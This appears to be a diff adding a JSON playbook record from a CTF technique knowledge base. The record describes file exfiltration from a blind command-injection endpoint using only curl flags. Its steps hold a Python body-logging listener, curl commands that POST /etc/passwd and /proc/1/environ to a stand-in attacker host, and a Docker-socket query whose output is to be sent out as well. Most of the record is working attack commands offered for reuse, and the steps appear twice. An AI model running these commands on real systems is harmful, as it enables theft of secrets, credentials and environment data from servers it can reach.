@@ -1,0 +1,339 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "web-blind-rce-file-exfil-curl-post",
+  "technique_id": "TECH-21A56B6B37C5E824",
+  "name": "Blind RCE File Exfiltration via curl POST",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "command_injection",
+  "platform": "Blind command execution / CTF",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "curl",
+    "HTTP",
+    "blind RCE"
+  ],
+  "description": "A command execution endpoint returns only OK/empty and blocks shell metacharacters such as $(), pipes, and redirection. Use curl's own flags to move data instead: --data-binary @/path POSTs a file to an attacker body-logging server, and -o /tmp/out writes HTTP/Docker API responses to a file for a later POST.",
+  "concept": "Exfiltrate files and command/API output from a blind RCE without a shell.",
+  "objective": "Exfiltrate files and command/API output from a blind RCE without a shell.",
+  "prerequisites": [],
+  "indicators": [
+    "endpoint returns only OK or empty output",
+    "shell metacharacters fail or are stripped",
+    "curl/wget present in the target container",
+    "need env, configs, or flag files"
+  ],
+  "flag_method": {
+    "method": "Read the exfiltrated body log for the flag.",
+    "location": "Attacker HTTP body log",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "When the wrapper uses execFile/no shell, >, $(), and pipes fail; curl's own flags still work.",
+    "--data-binary @file sends a file without a shell; -o writes an API response without redirection.",
+    "Use a body-logging server, not a plain http.server, to capture POST data.",
+    "Environment variables often contain the container flag and app secrets."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on New York Flankees: the admin exec endpoint returned only OK and blocked shell metacharacters; curl --data-binary @/proc/1/environ exfiltrated the container flag to an attacker body logger.",
+    "evidence": "POST /env body contained CTF_DOCKER_FLAG and CTF_ADMIN_PANEL_FLAG.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T16:39:57.419494+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on New York Flankees: the admin exec endpoint returned only OK and blocked shell metacharacters; curl --data-binary @/proc/1/environ exfiltrated the container flag to an attacker body logger. POST /env body contained CTF_DOCKER_FLAG and CTF_ADMIN_PANEL_FLAG.",
+  "when": {
+    "signals": [
+      "blind command execution",
+      "no output returned",
+      "redirection and command substitution fail"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "listener",
+      "order": 1,
+      "phase": "setup",
+      "title": "Start a body-logging HTTP server",
+      "action": "Run a small HTTP server that reads Content-Length for POST/PUT and writes the body to a log; a plain http.server logs only the path.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "from http.server import BaseHTTPRequestHandler,HTTPServer\nclass H(BaseHTTPRequestHandler):\n  def do_POST(self):\n    n=int(self.headers.get('Content-Length',0)); b=self.rfile.read(n)\n    open('/tmp/bodies.log','ab').write(b'=== '+self.path.encode()+b'\\n'+b+b'\\n')\n    self.send_response(200); self.end_headers(); self.wfile.write(b'OK')\n  def log_message(self,*a): pass\nHTTPServer(('0.0.0.0',9002),H).serve_forever()",
+      "language": "python",
+      "tool": "",
+      "expected": "Server listens on the attacker port and logs POST bodies.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use nc or a Flask endpoint if Python is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "test",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Test file POST exfiltration",
+      "action": "Send a known readable file to confirm the path and network reachability.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cmd=curl -X POST --data-binary @/etc/passwd http://ATTACKER:9002/test",
+      "commands": [
+        {
+          "shell": "cmd=curl -X POST --data-binary @/etc/passwd http://ATTACKER:9002/test",
+          "description": "",
+          "expected": "The passwd contents appear in the body log."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The passwd contents appear in the body log.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try wget --post-file=/etc/passwd URL; check egress with a plain curl GET.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exfil",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Exfiltrate environment, cmdline, and candidate flags",
+      "action": "Use the same curl POST for /proc/1/environ, /proc/1/cmdline, and likely flag/config paths. The environment often contains flag variables and app secrets.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cmd=curl -X POST --data-binary @/proc/1/environ http://ATTACKER:9002/env",
+      "commands": [
+        {
+          "shell": "cmd=curl -X POST --data-binary @/proc/1/environ http://ATTACKER:9002/env",
+          "description": "",
+          "expected": "Environment variables or flag file contents are captured."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Environment variables or flag file contents are captured.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try /proc/self/environ, app config paths, and files found via Docker API/image inspection.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "curl-o",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Write API output to a file for later POST",
+      "action": "When the target exposes a Unix socket or HTTP API and you need its response, use curl -o to save it without shell redirection, then POST the file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cmd=curl --unix-socket /var/run/docker.sock -o /tmp/images.json http://localhost/images/json",
+      "commands": [
+        {
+          "shell": "cmd=curl --unix-socket /var/run/docker.sock -o /tmp/images.json http://localhost/images/json",
+          "description": "",
+          "expected": "The response is saved and can be exfiltrated with --data-binary @/tmp/images.json."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The response is saved and can be exfiltrated with --data-binary @/tmp/images.json.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use curl -O or wget -O if -o is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "listener",
+      "order": 1,
+      "phase": "setup",
+      "title": "Start a body-logging HTTP server",
+      "action": "Run a small HTTP server that reads Content-Length for POST/PUT and writes the body to a log; a plain http.server logs only the path.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "from http.server import BaseHTTPRequestHandler,HTTPServer\nclass H(BaseHTTPRequestHandler):\n  def do_POST(self):\n    n=int(self.headers.get('Content-Length',0)); b=self.rfile.read(n)\n    open('/tmp/bodies.log','ab').write(b'=== '+self.path.encode()+b'\\n'+b+b'\\n')\n    self.send_response(200); self.end_headers(); self.wfile.write(b'OK')\n  def log_message(self,*a): pass\nHTTPServer(('0.0.0.0',9002),H).serve_forever()",
+      "language": "python",
+      "tool": "",
+      "expected": "Server listens on the attacker port and logs POST bodies.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use nc or a Flask endpoint if Python is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "test",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Test file POST exfiltration",
+      "action": "Send a known readable file to confirm the path and network reachability.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cmd=curl -X POST --data-binary @/etc/passwd http://ATTACKER:9002/test",
+      "commands": [
+        {
+          "shell": "cmd=curl -X POST --data-binary @/etc/passwd http://ATTACKER:9002/test",
+          "description": "",
+          "expected": "The passwd contents appear in the body log."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The passwd contents appear in the body log.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try wget --post-file=/etc/passwd URL; check egress with a plain curl GET.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exfil",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Exfiltrate environment, cmdline, and candidate flags",
+      "action": "Use the same curl POST for /proc/1/environ, /proc/1/cmdline, and likely flag/config paths. The environment often contains flag variables and app secrets.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cmd=curl -X POST --data-binary @/proc/1/environ http://ATTACKER:9002/env",
+      "commands": [
+        {
+          "shell": "cmd=curl -X POST --data-binary @/proc/1/environ http://ATTACKER:9002/env",
+          "description": "",
+          "expected": "Environment variables or flag file contents are captured."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Environment variables or flag file contents are captured.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try /proc/self/environ, app config paths, and files found via Docker API/image inspection.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "curl-o",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Write API output to a file for later POST",
+      "action": "When the target exposes a Unix socket or HTTP API and you need its response, use curl -o to save it without shell redirection, then POST the file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "cmd=curl --unix-socket /var/run/docker.sock -o /tmp/images.json http://localhost/images/json",
+      "commands": [
+        {
+          "shell": "cmd=curl --unix-socket /var/run/docker.sock -o /tmp/images.json http://localhost/images/json",
+          "description": "",
+          "expected": "The response is saved and can be exfiltrated with --data-binary @/tmp/images.json."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The response is saved and can be exfiltrated with --data-binary @/tmp/images.json.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use curl -O or wget -O if -o is unavailable.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3 http server"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T16:39:57.424516+00:00",
+  "updated_at": "2026-12-02T16:39:57.465897+00:00"
+}
